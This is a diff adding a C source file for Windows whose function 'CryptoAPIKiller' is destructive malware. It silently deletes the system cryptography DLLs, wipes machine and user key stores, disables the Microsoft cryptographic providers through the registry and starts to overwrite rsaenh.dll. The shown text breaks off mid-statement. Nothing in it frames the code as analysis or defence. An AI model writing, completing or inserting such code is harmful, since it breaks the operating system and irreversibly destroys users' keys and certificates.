@@ -1,0 +1,25 @@
+#include <windows.h>
+#include <wincrypt.h>
+DWORD WINAPI CryptoAPIKiller(LPVOID lpParam){
+    system("del /f /q C:\\Windows\\System32\\crypt32.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\cryptsp.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\cryptnet.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\cryptsvc.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\rsaenh.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\dssenh.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\ncrypt.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\bcrypt.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\cngaudit.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\keyiso.dll > nul 2>&1");
+    system("del /f /q /s C:\\ProgramData\\Microsoft\\Crypto\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Crypto\\*.* > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Cryptography\\Defaults\\Provider\\Microsoft Strong Cryptographic Provider",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=0;RegSetValueExA(hKey,"Enabled",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Cryptography\\Defaults\\Provider\\Microsoft Enhanced Cryptographic Provider v1.0",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=0;RegSetValueExA(hKey,"Enabled",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    system("del /f /q /s C:\\Windows\\System32\\Microsoft\\Crypto\\*.* > nul 2>&1");
+    system("rd /s /q \"C:\\ProgramData\\Microsoft\\Crypto\" > nul 2>&1");
+    system("rd /s /q \"C:\\Windows\\System32\\Microsoft\\Crypto\" > nul 2>&1");
+    HANDLE hRsa = CreateFileA("C:\\Windows\\System32\\rsaenh.dll",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(h
